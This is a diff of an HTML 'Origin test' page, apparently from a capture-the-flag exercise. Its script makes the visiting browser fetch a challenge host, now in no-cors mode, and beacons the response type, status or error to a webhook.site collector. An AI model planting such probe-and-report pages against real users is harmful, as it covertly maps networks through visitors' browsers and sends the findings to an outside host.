@@ -3,13 +3,15 @@
 <body>
 <h2>Origin test</h2>
 <script>
-fetch("https://ctf.openpandora.tech:18443/")
-  .then(r => {
-    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=challenge-origin&status=" + r.status);
-  })
-  .catch(e => {
-    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=challenge-origin&error=" + encodeURIComponent(e.message));
-  });
+fetch("https://ctf.openpandora.tech:18443/", {
+    mode: "no-cors"
+})
+.then(r => {
+    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=no-cors&result=" + r.type + "&status=" + r.status);
+})
+.catch(e => {
+    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=no-cors&error=" + encodeURIComponent(e.message));
+});
 </script>
 </body>
 </html>
